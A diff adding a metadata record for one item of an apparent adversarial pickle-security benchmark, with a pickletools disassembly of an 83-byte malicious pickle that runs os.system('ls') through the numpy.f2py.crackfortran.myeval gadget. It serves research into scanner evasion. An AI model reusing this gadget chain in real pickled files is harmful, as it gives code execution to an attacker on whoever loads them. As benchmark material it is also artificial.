@@ -1,0 +1,31 @@
+# meta for t1_pc_f2py_myeval.pkl
+benchmark_id:   38
+tier:           T1
+container_format: pkl
+attack_surface: S1
+marker:         (inline; os.system('ls') via myeval chain)
+gadget_chain:   numpy.f2py.crackfortran.myeval
+collected_from: /home/yu/pickle_research/PickleCloak/gadget/exploits/malicious_pkls/exp_31.pkl
+collected_at:   2026-06-10T02:58:59.653705-04:00
+size_bytes:     83
+sha256:         1ff1ac96c55b1cc8815370170da2ec1a3663ab3a7b921df00b11868389857e0e
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T1/t1_pc_f2py_myeval.pkl: data
+
+## pickletools (best-effort)
+    0: \x80 PROTO      4 Protocol version indicator.
+    2: \x95 FRAME      72 Indicate the beginning of a new frame.
+   11: \x8c SHORT_BINUNICODE 'numpy.f2py.crackfortran' Push a Python Unicode string object.
+   36: \x8c SHORT_BINUNICODE 'myeval'                  Push a Python Unicode string object.
+   44: \x93 STACK_GLOBAL                               Push a global object (module.attr) on the stack.
+   45: \x94 MEMOIZE    (as 0)                          Store the stack top into the memo.  The stack is not popped.
+   46: \x94 MEMOIZE    (as 1)                          Store the stack top into the memo.  The stack is not popped.
+   47: h    BINGET     1                               Read an object from the memo and push it on the stack.
+   49: \x8c SHORT_BINUNICODE '__import__("os").system("ls")' Push a Python Unicode string object.
+   80: \x85 TUPLE1 Build a one-tuple out of the topmost item on the stack.
+   81: R    REDUCE Push an object built from a callable and an argument tuple.
+   82: .    STOP   Stop the unpickling machine.
+highest protocol among opcodes = 4
+
+[pickletools error] ValueError: stack not empty after STOP: [any]
